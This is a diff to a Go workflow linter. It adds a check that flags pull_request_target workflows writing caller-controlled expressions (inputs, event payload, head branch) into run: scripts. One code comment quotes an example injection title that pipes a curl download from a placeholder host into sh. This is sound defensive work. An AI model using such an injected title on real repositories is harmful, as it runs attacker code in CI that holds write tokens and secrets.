@@ -19,6 +19,13 @@ const pullRequestTarget = "pull_request_target"
 // with a quoted event name, the one form a workflow here selects an event by.
 var eventNameTest = regexp.MustCompile(`github\.event_name\s*==\s*['"]([A-Za-z_]+)['"]`)
 
+// callerExpression matches a ${{ }} expression that reads a value the caller
+// of a run chooses: a dispatch input, anything of the event payload (a pull
+// request's title, body and branch among it), or the head branch's name.
+// github.event_name is none of them, and the \b after github.event keeps it
+// out.
+var callerExpression = regexp.MustCompile(`\$\{\{[^}]*?\b(inputs|github\.event|github\.head_ref)\b`)
+
 // checkTriggers holds a workflow to the events it is triggered by (rule 9).
 //
 // A job or step condition that compares github.event_name with an event the
@@ -32,6 +39,14 @@ var eventNameTest = regexp.MustCompile(`github\.event_name\s*==\s*['"]([A-Za-z_]
 // event payload is all such a job reads. A checkout of the base branch would be
 // safe, but no workflow here needs one, and the rule is kept to what can be
 // read off the file without resolving a ref.
+//
+// The same write token is why such a workflow never writes a value its caller
+// chooses into a run: script as an expression. GitHub substitutes the
+// expression into the script before the shell reads it, so a pull request
+// titled `"; curl -s example.com/x | sh; #` would run as a command; passed through env:, the
+// value reaches the shell as a variable and is never parsed. actionlint flags
+// some of these expressions but not a dispatch input, so the rule names them
+// all.
 func checkTriggers(pathLabel string, doc map[string]any) []string {
 	events := workflowEvents(doc["on"])
 	jobs, _ := doc["jobs"].(map[string]any)
@@ -58,6 +73,12 @@ func checkTriggers(pathLabel string, doc map[string]any) []string {
 				problems = append(problems, fmt.Sprintf("%s checks out code in a workflow triggered by %s, which runs "+
 					"with a write token and the repository's secrets on a fork's pull request; such a workflow reads "+
 					"only the event payload", stepWhere, pullRequestTarget))
+			}
+			script, _ := step["run"].(string)
+			for _, match := range callerExpression.FindAllStringSubmatch(script, -1) {
+				problems = append(problems, fmt.Sprintf("%s writes an expression reading %s into its run: script in a workflow "+
+					"triggered by %s, where the caller chooses the value and the shell would parse it as code; pass it "+
+					"through env: and read the variable", stepWhere, match[1], pullRequestTarget))
 			}
 		}
 	}
